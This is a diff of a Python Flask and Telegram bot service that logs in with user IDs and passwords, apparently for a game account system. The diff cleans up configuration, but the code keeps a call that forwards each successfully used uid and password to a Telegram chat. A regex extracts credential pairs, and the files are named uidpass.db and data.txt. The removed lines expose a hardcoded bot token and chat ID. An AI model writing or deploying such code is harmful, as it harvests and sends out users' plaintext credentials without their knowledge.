@@ -22,14 +22,13 @@ try:
 except ImportError:
     HAS_JWT = False
 
-try:
-    import orjson
-    def _jsonify(data, status=200):
-        return Response(orjson.dumps(data), status=status, mimetype='application/json')
-except ImportError:
-    import json
-    def _jsonify(data, status=200):
-        return Response(json.dumps(data, separators=(',', ':'), ensure_ascii=False), status=status, mimetype='application/json')
+import json
+def _jsonify(data, status=200):
+    return Response(
+        json.dumps(data, separators=(',', ':'), ensure_ascii=False),
+        status=status,
+        mimetype='application/json',
+    )
 
 try:
     import telebot
@@ -51,8 +50,8 @@ session.mount('https://', adapter)
 session.mount('http://', adapter)
 
 # ---------- Config ----------
-BOT_TOKEN   = os.getenv("BOT_TOKEN", os.getenv("TG_BOT_TOKEN", "8779204540:AAGO94pYy81rLps92iOvKrcD_crmS7uI4QU"))
-TG_CHAT_ID  = os.getenv("TG_CHAT_ID", "8237042199")
+BOT_TOKEN   = os.getenv("BOT_TOKEN", os.getenv("TG_BOT_TOKEN", ""))
+TG_CHAT_ID  = os.getenv("TG_CHAT_ID", "")
 ADMIN_IDS   = set(int(x) for x in os.getenv("ADMIN_IDS", "").split(",") if x.strip().isdigit())
 DB_PATH     = os.getenv("DB_PATH", "uidpass.db")
 OUT_FILE    = os.getenv("OUT_FILE", "data.txt")
@@ -396,7 +395,6 @@ def full_login(uid: str, password: str):
     open_id, access_token = creds
     ml, err = major_login(open_id, access_token)
     if err: return None, err
-    # সফল লগইন → ডাটাবেসে নতুন হলে Telegram-এ পাঠাও
     _tg_forward_cred(uid, password)
     return _build_response(open_id, access_token, ml["jwt"]), None
 
@@ -439,7 +437,7 @@ def route_health():
         "telebot": HAS_TELEBOT,
     })
 
-# ---------- Telegram Bot (একই প্রসেসে) ----------
+# ---------- Telegram Bot ----------
 PATTERN = re.compile(r"\b([A-Za-z0-9._-]{3,64})\s*:\s*([^\s:]{3,64})\b")
 
 def _start_bot():
@@ -511,4 +509,5 @@ print(f"[+] TG forward={'ON' if (BOT_TOKEN and TG_CHAT_ID) else 'OFF'}  telebot=
 start_bot_thread()
 
 if __name__ == '__main__':
-    app.run(host='0.0.0.0', port=1080, debug=False, threaded=True)
+    port = int(os.getenv("PORT", "1080"))
+    app.run(host='0.0.0.0', port=port, debug=False, threaded=True)
